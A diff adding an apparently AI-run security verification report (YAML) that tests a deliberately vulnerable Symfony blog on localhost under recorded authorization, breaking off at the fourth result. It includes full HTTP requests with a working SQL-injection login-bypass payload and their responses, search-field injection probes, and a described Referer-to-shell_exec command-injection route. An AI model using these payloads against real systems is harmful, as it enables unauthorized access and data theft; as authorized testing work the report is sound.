@@ -1,0 +1,3244 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-27T20:49:33.200903Z'
+  verifier_version: 0.1.0a1 (49e9ec3d, 2026-12-27)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 123
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/vulnerable-symfony/standard/20261227-202742/assessment/appsec-assessment-vulnerable-symfony-standard.yaml
+  source_assessment_sha256: 702cf02ee825bafb8cf68cd8e449ddd007b37db75e95ce85af9c2ba53797e817
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/vulnerable-symfony/standard/20261227-202742/verification/scope.yaml
+    sha256: 8b3949056fc8d7b555b54b84671d8e2fc88b86476fdede2074f6a1ce47011526
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-27T20:43:53Z'
+    window_until: '2026-12-28T08:48:53Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-27T20:48:54.487532Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 2000
+    max_duration_s: 7200.0
+    rate_rps: 5
+    cost_limit_usd: 30.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 1
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 13
+    not_attempted: 24
+    total: 38
+    confirmed_in_code: 7
+    weakness_in_code: 6
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  run_plan:
+    status: used
+    summary: 'Run tests in order of severity and ease: unauthenticated critical SQLi/RCE/traversal
+      first, then authenticated privilege-escalation and IDOR findings grouped by
+      shared account setup, then lower-severity XSS/SSRF/info-exposure. No results
+      are claimed; this only sets the test order and prerequisites.'
+    shared_preparations:
+    - preparation: Two non-admin test accounts (account-1 as caller, account-2 as
+        victim/promotion target), both logged in via proof_browser where needed.
+      findings:
+      - T-005
+      - T-025
+      - T-024
+      - T-035
+    - preparation: A single logged-in account-1 session for actions against the attacker's
+        own resources (about field, comment, avatar URL).
+      findings:
+      - T-004
+      - T-011
+      - T-022
+      - T-019
+    unplanned: []
+  model_phases:
+    Test agent:
+      calls: 104
+      seconds: 923.7439999999997
+      usd: 1.650567300000001
+    Technical QA:
+      calls: 10
+      seconds: 110.0
+      usd: 0.3582348
+    Presentation:
+      calls: 3
+      seconds: 17.995
+      usd: 0.0286019
+    Evidence QA:
+      calls: 3
+      seconds: 24.748
+      usd: 0.0606128
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-003
+    match_key: src/repository/userrepository.php|CWE-89
+    instance: src/Repository/UserRepository.php:74
+    title: SQL injection in login query — UserRepository.php:74
+    cwe: CWE-89
+    variant: v1
+    variant_digest: 11f129e893c3ad4d9d37da9a8796d4faedbaeb150a0ea8657e1025e65010de8c
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: Source confirms raw string concatenation of
+    the email parameter into SQL at UserRepository.php:74 with no escaping. Behavioral
+    testing showed baseline (plain non-existent email) and the false SQL predicate
+    variant both return identical 200 login pages, while the true predicate variant
+    returned a 302 redirect to ''/'' consistent with a successful login bypass. However,
+    the Verifier''s proof protocol requires each generated control (baseline, positive,
+    negative, positive_other, negative_other) to be sent twice to establish a stable
+    two-class split; due to budget exhaustion only one baseline, one positive, and
+    one negative request were sent, and positive_other/negative_other were never sent.
+    The proof_feedback step explicitly reported the control set as incomplete/insufficient.
+    Without the full repeated control set, the behavioral difference observed, while
+    suggestive, does not meet the confirmation bar. Earlier proof attempt was not
+    accepted: repeat every declared control at least twice using distinct requests;
+    so far baseline 1 of 2, positive 1 of 2, negative 1 of 2, positive_other 0 of
+    2, negative_other 0 of 2'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - repeat every declared control at least twice using distinct requests; so far
+      baseline 1 of 2, positive 1 of 2, negative 1 of 2, positive_other 0 of 2, negative_other
+      0 of 2
+    claimed: confirmed
+  identities_used:
+  - unauthenticated
+  state_changes: []
+  deviation: Could not complete the required two-repetition control set (positive_other/negative_other
+    not sent) due to exhausted decision budget.
+  observations:
+  - UserRepository.php:74 concatenates $email directly into raw SQL with no binding,
+    confirmed by source read.
+  - Baseline and false-predicate requests both yielded 200 OK login pages of identical
+    length (1471 bytes).
+  - True-predicate request yielded a 302 redirect to '/', differing from baseline/false,
+    suggestive of injection-driven login bypass but not confirmed under the full required
+    control repetition.
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Experiment without proof: no syntax-breaking metacharacter raised a backend engine
+    error; a generic failure or a validation message is not proof'
+  - 'Experiment without proof: the controls stopped at step 33, where control ''true
+    #1'' was redirected (HTTP 302) and did not reach the handler'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-003-11f129e893c3ad4d-poc.har
+    redacted: true
+    sha256: 54baec2d53cfba10d5c76067f7e666ea547e88b423ff5ce1ef1a9461cb502cac
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-003-11f129e893c3ad4d-sql-injection-in-login-query-http-1.png
+    sha256: c7a47a50690bd6236a3540aa1ba42a8edb1b779f7acefb43b336d777a6fa5434
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 6
+    composed_by: verifier
+    overview: true
+  poc:
+    file: evidence/T-003-11f129e893c3ad4d-poc.har
+    steps:
+    - step: 4
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 6
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 8
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 9
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 10
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 11
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 12
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 13
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 14
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 15
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 16
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 17
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 18
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 19
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 20
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 21
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 22
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 23
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 24
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 25
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 26
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: false
+    - step: 27
+      line: http_request GET http://127.0.0.1:32768/admin as anonymous → 302, 358
+        bytes
+      decisive: false
+    - step: 32
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: true
+    - step: 33
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 302, 250
+        bytes
+      decisive: true
+    - step: 38
+      line: http_request POST http://127.0.0.1:32768/login as anonymous → 200, 1471
+        bytes
+      decisive: true
+    shown:
+    - step: 32
+      request: 'POST /login HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        content-length: 78
+
+        content-type: application/x-www-form-urlencoded
+
+
+        password=%5Bcredential+withheld%5D&email=vrf82b9e77b_nonexistent%40example.com'
+      elapsed_ms: 15
+      response: "HTTP/1.1 200 OK\ndate: Sun, 27 Dec 2026 20:50:32 GMT\nserver: Apache\n\
+        set-cookie: USER_PREF=[admin-1 session]; expires=Mon, 27-Dec-2027 20:50:32\
+        \ GMT; Max-Age=31536000\ncache-control: max-age=0, must-revalidate, private\n\
+        expires: Sun, 27 Dec 2026 20:50:32 GMT\nvary: Accept-Encoding\ncontent-encoding:\
+        \ gzip\nkeep-alive: timeout=5, max=100\nconnection: Keep-Alive\ntransfer-encoding:\
+        \ chunked\ncontent-type: text/html; charset=UTF-8\n\n<!DOCTYPE html>\n<html>\n\
+        <head>\n    <meta charset=\"UTF-8\">\n    <title>Login</title>\n\n       \
+        \     \n                    <link rel=\"stylesheet\" href=\"https://cdn.jsdelivr.net/npm/water.css@2/out/light.css\"\
+        >\n                <link rel=\"stylesheet\" href=\"/css/styles.css\">\n\n\
+        \    \n            \n    </head>\n<body>\n<div>\n    <header>\n    <h1>My\
+        \ super Blog</h1>\n    <nav>\n        <ul>\n            <li><a href=\"/\"\
+        >Home</a></li>\n                                        <li><a href=\"/login\"\
+        >Login</a></li>\n                <li><a href=\"/register\">Register</a></li>\n\
+        \                    </ul>\n    </nav>\n    </header>\n\n    <div class=\"\
+        container\">\n        \n        <form class=\"login\" action=\"/login\" method=\"\
+        post\">\n            <label>\n                <input name=\"email\" type=\"\
+        text\" placeholder=\"Email\">\n            </label>\n            <label>\n\
+        \                <input name=\"password\" type=\"password\" placeholder=\"\
+        Password\">\n            </label>\n            <div>\n                <a href=\"\
+        /reset\">Forgot password?</a>\n            </div>\n            <button type=\"\
+        submit\">Login</button>\n        </form>\n\n        \n<div class=\"message\"\
+        >\n            <div class=\"flash flash-error\">\n            Invalid credentials\n\
+        \        </div>\n    \n        </div>\n    </div>\n\n    <div id=\"float-message\"\
+        \ style=\"display: none\">\n    </div>\n\n    <footer>\n        <p>My super\
+        \ Blog - 2026</p>\n        <a href=\"/legal\">Legal notice</a>\n    </footer>\n\
+        \n    <script src=\"/js/script.js\"></script>\n</div>\n</body>\n</html>\n"
+      role: normal
+      role_label: baseline input
+      request_excerpt: 'POST /login HTTP/1.1
+
+        content-type: application/x-www-form-urlencoded
+
+
+        password=%5Bcredential+withheld%5D&email=vrf82b9e77b_nonexistent%40example.com'
+      response_excerpt: "⟦HTTP/1.1 200 OK⟧\nset-cookie: USER_PREF=[admin-1 session];\
+        \ expires=Mon, 27-Dec-2027 20:50:32 GMT; Max-Age=31536000\ncontent-type: text/html;\
+        \ charset=UTF-8\n\n[…]\n<html>\n<head>\n    <meta charset=\"UTF-8\">\n   \
+        \ ⟦<title>Login</title>⟧\n\n            \n                    <link rel=\"\
+        stylesheet\" href=\"https://cdn.jsdelivr.net/npm/water.css@2/out/light.css\"\
+        >\n                <link rel=\"stylesheet\" href=\"/css/styles.css\">\n\n\
+        \    \n            \n    </head>\n[…]\n[…] excerpt; full record in HAR"
+      facts: []
+    - step: 33
+      request: 'POST /login HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        content-length: 110
+
+        content-type: application/x-www-form-urlencoded
+
+
+        password=%5Bcredential+withheld%5D&email=vrf82b9e77b_nonexistent%40example.com%27+OR+%28478908%3D478908%29+--+'
+      elapsed_ms: 8
+      response: "HTTP/1.1 302 Found\ndate: Sun, 27 Dec 2026 20:50:33 GMT\nserver:\
+        \ Apache\ncache-control: max-age=0, must-revalidate, private\nlocation: /\n\
+        expires: Sun, 27 Dec 2026 20:50:33 GMT\nset-cookie: PHPSESSID=[session cookie];\
+        \ path=/\nkeep-alive: timeout=5, max=99\nconnection: Keep-Alive\ntransfer-encoding:\
+        \ chunked\ncontent-type: text/html; charset=utf-8\n\n<!DOCTYPE html>\n<html>\n\
+        \    <head>\n        <meta charset=\"UTF-8\" />\n        <meta http-equiv=\"\
+        refresh\" content=\"0;url='/'\" />\n\n        <title>Redirecting to /</title>\n\
+        \    </head>\n    <body>\n        Redirecting to <a href=\"/\">/</a>.\n  \
+        \  </body>\n</html>"
+      role: attack
+      role_label: true condition
+      request_excerpt: 'POST /login HTTP/1.1
+
+        content-type: application/x-www-form-urlencoded
+
+
+        password=%5Bcredential+withheld%5D&email=⟦vrf82b9e77b_nonexistent%40example.com%27+OR+%28478908%3D478908%29+--+⟧'
+      response_excerpt: "⟦HTTP/1.1 302 Found⟧\nlocation: /\nset-cookie: PHPSESSID=[session\
+        \ cookie]; path=/\ncontent-type: text/html; charset=utf-8\n\n<!DOCTYPE html>\n\
+        <html>\n    <head>\n        <meta charset=\"UTF-8\" />\n        <meta http-equiv=\"\
+        refresh\" content=\"0;url='/'\" />\n\n        ⟦<title>Redirecting to /</title>⟧\n\
+        \    </head>\n    <body>\n        Redirecting to <a href=\"/\">/</a>.\n  \
+        \  </body>\n</html>"
+      facts:
+      - 'input, decoded: vrf82b9e77b_nonexistent@example.com''+OR+(478908=478908)+--+'
+      - 'Compared with the false condition in step 38: status 302 instead of 200;
+        the answer differs (1471 → 250 characters).'
+    - step: 38
+      request: 'POST /login HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        content-length: 110
+
+        content-type: application/x-www-form-urlencoded
+
+
+        password=%5Bcredential+withheld%5D&email=vrf82b9e77b_nonexistent%40example.com%27+OR+%28478908%3D481908%29+--+'
+      elapsed_ms: 15
+      response: "HTTP/1.1 200 OK\ndate: Sun, 27 Dec 2026 20:51:38 GMT\nserver: Apache\n\
+        set-cookie: USER_PREF=[admin-1 session]; expires=Mon, 27-Dec-2027 20:51:38\
+        \ GMT; Max-Age=31536000\ncache-control: max-age=0, must-revalidate, private\n\
+        expires: Sun, 27 Dec 2026 20:51:38 GMT\nvary: Accept-Encoding\ncontent-encoding:\
+        \ gzip\nkeep-alive: timeout=5, max=100\nconnection: Keep-Alive\ntransfer-encoding:\
+        \ chunked\ncontent-type: text/html; charset=UTF-8\n\n<!DOCTYPE html>\n<html>\n\
+        <head>\n    <meta charset=\"UTF-8\">\n    <title>Login</title>\n\n       \
+        \     \n                    <link rel=\"stylesheet\" href=\"https://cdn.jsdelivr.net/npm/water.css@2/out/light.css\"\
+        >\n                <link rel=\"stylesheet\" href=\"/css/styles.css\">\n\n\
+        \    \n            \n    </head>\n<body>\n<div>\n    <header>\n    <h1>My\
+        \ super Blog</h1>\n    <nav>\n        <ul>\n            <li><a href=\"/\"\
+        >Home</a></li>\n                                        <li><a href=\"/login\"\
+        >Login</a></li>\n                <li><a href=\"/register\">Register</a></li>\n\
+        \                    </ul>\n    </nav>\n    </header>\n\n    <div class=\"\
+        container\">\n        \n        <form class=\"login\" action=\"/login\" method=\"\
+        post\">\n            <label>\n                <input name=\"email\" type=\"\
+        text\" placeholder=\"Email\">\n            </label>\n            <label>\n\
+        \                <input name=\"password\" type=\"password\" placeholder=\"\
+        Password\">\n            </label>\n            <div>\n                <a href=\"\
+        /reset\">Forgot password?</a>\n            </div>\n            <button type=\"\
+        submit\">Login</button>\n        </form>\n\n        \n<div class=\"message\"\
+        >\n            <div class=\"flash flash-error\">\n            Invalid credentials\n\
+        \        </div>\n    \n        </div>\n    </div>\n\n    <div id=\"float-message\"\
+        \ style=\"display: none\">\n    </div>\n\n    <footer>\n        <p>My super\
+        \ Blog - 2026</p>\n        <a href=\"/legal\">Legal notice</a>\n    </footer>\n\
+        \n    <script src=\"/js/script.js\"></script>\n</div>\n</body>\n</html>\n"
+      role: attack
+      role_label: false condition
+      request_excerpt: 'POST /login HTTP/1.1
+
+        content-type: application/x-www-form-urlencoded
+
+
+        password=%5Bcredential+withheld%5D&email=⟦vrf82b9e77b_nonexistent%40example.com%27+OR+%28478908%3D481908%29+--+⟧'
+      response_excerpt: "⟦HTTP/1.1 200 OK⟧\nset-cookie: USER_PREF=[admin-1 session];\
+        \ expires=Mon, 27-Dec-2027 20:51:38 GMT; Max-Age=31536000\ncontent-type: text/html;\
+        \ charset=UTF-8\n\n[…]\n<html>\n<head>\n    <meta charset=\"UTF-8\">\n   \
+        \ ⟦<title>Login</title>⟧\n\n            \n                    <link rel=\"\
+        stylesheet\" href=\"https://cdn.jsdelivr.net/npm/water.css@2/out/light.css\"\
+        >\n                <link rel=\"stylesheet\" href=\"/css/styles.css\">\n\n\
+        \    \n            \n    </head>\n[…]\n[…] excerpt; full record in HAR"
+      facts:
+      - 'input, decoded: vrf82b9e77b_nonexistent@example.com''+OR+(478908=481908)+--+'
+      - 'Compared with the normal request in step 32: same status 200, the identical
+        answer, compared in code over the whole body.'
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning:
+  - step: 3
+    path: /login
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 31
+    path: /login
+    hypothesis: The email field is concatenated unescaped into the SQL literal at
+      UserRepository.php:74; a true OR-predicate makes the query match the first user
+      row and the controller redirects to app_blog (login success), while a false
+      predicate keeps rendering the login page like baseline.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-003-11f129e893c3ad4d
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: proof
+      detail: 'Steps 32/33/38 show a clean three-way split consistent with the hypothesis:
+        baseline (200, login page, hash 61a8...) and false-predicate (200, identical
+        hash 61a8... to baseline, step 38) both fail, while true-predicate (step 33)
+        alone produces a 302 redirect to ''/''. This is strong behavioral evidence,
+        but the proof_contract requires each control sent twice and positive_other/negative_other
+        were never sent, so the protocol''s repetition bar is not met and budget is
+        exhausted (remaining_steps=1).'
+      question: Given budget exhaustion, can the single-repetition evidence (baseline/false
+        identical, true distinct) be weighed as partial confirmation rather than fully
+        inconclusive, or does the contract strictly require the second repetition
+        and positive_other/negative_other before any non-inconclusive verdict?
+    - code: interpretation
+      detail: No request ever captured or tested the session cookie from the true-predicate
+        response (step 33). The redirect to '/' is consistent with security->login()
+        having been called, but nothing confirms a session was actually established
+        nor which account was logged in (admin vs account-1).
+      question: Is there budget to issue one more request using the Set-Cookie from
+        step 33's response against a role-gated route (e.g., /admin) to confirm an
+        authenticated session was created and identify the account, or must the verdict
+        stand on the redirect-only signal alone?
+    observations:
+    - step: 33
+      status: open
+      review: 1
+      summary: True-predicate injection (' OR (478908=478908) -- ) produced a 302
+        redirect to '/' versus the baseline's 200 login page render, a behavioral
+        difference that was not further investigated (no cookie/session check, no
+        negative-predicate comparison) before concluding inconclusive.
+    - step: 32
+      status: observed
+      review: 1
+      summary: Baseline POST with a non-injected nonexistent email returns HTTP 200
+        rendering the login page, establishing the 'failure' behavior to compare against.
+    - step: 33
+      status: observed
+      review: 2
+      summary: True-predicate injection (OR 478908=478908) produced a 302 redirect
+        to '/' , differing from baseline.
+    - step: 38
+      status: observed
+      review: 2
+      summary: False-predicate injection (OR 478908=481908) produced a 200 response
+        with body hash identical to the baseline (step 32), showing the SQL logic—not
+        mere syntax—drives the behavioral difference.
+    - step: 33
+      status: open
+      review: 2
+      summary: Whether a session cookie was actually set and which account it authenticates
+        was never checked; redirect target alone does not confirm login identity.
+    - step: 39
+      status: open
+      review: 2
+      summary: Proof contract flags missing repeated controls (2x each) and missing
+        positive_other/negative_other runs, leaving the confirmation bar formally
+        unmet despite the clear single-pass behavioral split.
+  selection_reason: null
+  run_plan:
+    position: 1
+    approach: As unauthenticated [redacted], POST /login with email=' OR 1=1 -- and
+      any password; observe whether a session is created and for which account (check
+      /admin or profile to see identity).
+    needs: []
+    builds_on: []
+    shared_preparations: []
+  target_location:
+    source_file: src/Repository/UserRepository.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:49:33.202210Z'
+    finished: '2026-12-27T20:52:29.347039Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-002
+  finding_ref:
+    id: T-012
+    match_key: src/repository/postrepository.php|CWE-89
+    instance: src/Repository/PostRepository.php:64
+    title: SQL injection in blog search — PostRepository.php:64
+    cwe: CWE-89
+    variant: v1
+    variant_digest: 1b4129b569f54db377730b22dc470d73940348af0020e173f5ef388a8806e143
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: inconclusive
+  confidence: null
+  rationale: 'stopped: action repetition allowance exhausted; no further execution'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Experiment without proof: no syntax-breaking metacharacter raised a backend engine
+    error; a generic failure or a validation message is not proof'
+  limits_hit: stagnation
+  evidence:
+  - kind: har
+    path: evidence/T-012-1b4129b569f54db3-poc.har
+    redacted: true
+    sha256: 6aac5f2f30d55a7237e5b4bd2238e47b8c39e9415b4f9ce6edc302a453b36603
+    note: may show target data; review before sharing
+  poc:
+    file: evidence/T-012-1b4129b569f54db3-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%27 as anonymous
+        → 500, 1017 bytes
+      decisive: false
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%27%27 as
+        anonymous → 200, 1291 bytes
+      decisive: false
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%22 as anonymous
+        → 200, 1290 bytes
+      decisive: false
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%22%22 as
+        anonymous → 200, 1291 bytes
+      decisive: false
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%60 as anonymous
+        → 200, 1290 bytes
+      decisive: false
+    - step: 8
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%60%60 as
+        anonymous → 200, 1291 bytes
+      decisive: false
+    - step: 9
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%27 as anonymous
+        → 500, 1017 bytes
+      decisive: false
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%27%27 as
+        anonymous → 200, 1291 bytes
+      decisive: false
+    - step: 11
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%22 as anonymous
+        → 200, 1290 bytes
+      decisive: false
+    - step: 12
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%22%22 as
+        anonymous → 200, 1291 bytes
+      decisive: false
+    - step: 13
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%60 as anonymous
+        → 200, 1290 bytes
+      decisive: false
+    - step: 14
+      line: http_request GET http://127.0.0.1:32768/search?s=zzzznomatch%60%60 as
+        anonymous → 200, 1291 bytes
+      decisive: false
+    shown: []
+  planning:
+  - step: 2
+    path: /search
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 17
+    path: /search
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-012-1b4129b569f54db3
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  run_plan:
+    position: 2
+    approach: As unauthenticated [redacted], GET /search?s= with a UNION-based SQLi
+      payload; observe whether response includes [redacted] table data (emails/hashes)
+      not belonging to posts.
+    needs: []
+    builds_on: []
+    shared_preparations: []
+  target_location:
+    source_file: src/Repository/PostRepository.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:52:29.349931Z'
+    finished: '2026-12-27T20:52:57.043976Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-003
+  finding_ref:
+    id: T-002
+    match_key: src/services/analytics.php|CWE-78
+    instance: src/Services/Analytics.php:32
+    title: OS command injection
+    cwe: CWE-78
+    variant: variant-001
+    variant_digest: c655d70cc89cffb2b887d5779eda989a0ef38a755de0b2bb08ed4472d8db1c00
+    location: src/Services/Analytics.php:32
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: mechanism-specific'
+  verdict: inconclusive
+  confidence: low
+  rationale: This variant requires setting a custom Referer header on GET /, which
+    the available http_request tool cannot do (no header parameter), and no browser-navigation
+    action is available in this run's toolset to indirectly trigger it. check_prerequisite
+    cannot determine trackingEnabled either, since it only inspects recorded runtime
+    answers and no request reaching Analytics::track() with an observable tracking
+    side-effect has been made. Source review (step 1) confirms the sink exists (shell_exec
+    with unescaped Referer) but without a way to control the Referer header, the attack
+    cannot be exercised against the running target in this environment.
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - src/Services/Analytics.php confirms unescaped Referer concatenated into shell_exec
+    at line 32, validated only by FILTER_VALIDATE_URL which does not block shell metacharacters.
+  - No tool in this session supports setting custom HTTP headers or browser navigation
+    to indirectly set Referer, so the finding's required input vector (header) is
+    unavailable for testing.
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-002-c655d70cc89cffb2
+    - T-002-f918fef67a42dbaf
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: coverage
+      detail: The inconclusive verdict rests only on http_request lacking a header
+        parameter, but capabilities.browser is true. A browser navigation to a page/link
+        whose URL itself is the crafted payload would cause the browser to naturally
+        send that value as the Referer header on the subsequent request to GET /,
+        without needing a custom-header API. This route was not attempted before concluding
+        the variant untestable.
+      question: Can the browser capability be driven to navigate such that the Referer
+        header sent to GET / contains the command-substitution payload, with the callback
+        capability used to detect out-of-band execution?
+    - code: prerequisite
+      detail: The run_plan lists confirming trackingEnabled as a need, and check_prerequisite
+        is an available action, yet it was never invoked. Declaring the variant inconclusive
+        without first checking the one prerequisite the plan itself flagged leaves
+        an available, low-cost verification step unused.
+      question: Was check_prerequisite run against trackingEnabled before concluding
+        inconclusive, and if not, what prevented running it first?
+    observations:
+    - step: 1
+      status: observed
+      review: 1
+      summary: 'Source review confirms the sink: HTTP_REFERER is read, validated only
+        by FILTER_VALIDATE_URL, concatenated unescaped into a curl command string,
+        and executed via shell_exec, gated behind trackingEnabled.'
+    - step: 1
+      status: open
+      review: 1
+      summary: Whether trackingEnabled is true in the running target configuration
+        remains unchecked and unverified at runtime.
+    - step: 1
+      status: observed
+      review: 2
+      summary: 'Source confirms sink: shell_exec runs curl with unescaped $_SERVER[''HTTP_REFERER'']
+        value validated only by filter_var FILTER_VALIDATE_URL, gated by trackingEnabled
+        flag whose runtime value is unknown.'
+  selection_reason: null
+  run_plan:
+    position: 3
+    approach: As unauthenticated [redacted], GET / with Referer header containing
+      a command-substitution payload reaching the callback listener (e.g. curl to
+      listener); observe callback listener hit confirming command execution as web
+      [redacted].
+    needs:
+    - confirmation trackingEnabled is true in this deployment
+    builds_on: []
+    shared_preparations: []
+  target_location:
+    source_file: src/Services/Analytics.php
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-27T20:52:57.045234Z'
+    finished: '2026-12-27T20:53:46.227084Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-004
+  finding_ref:
+    id: T-004
+    match_key: src/twig/templatefromstringextension.php|CWE-1336
+    instance: src/Twig/TemplateFromStringExtension.php:22
+    title: Server-side template injection — TemplateFromStringExtension.php:22
+    cwe: CWE-1336
+    variant: null
+    variant_digest: null
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: mechanism-specific'
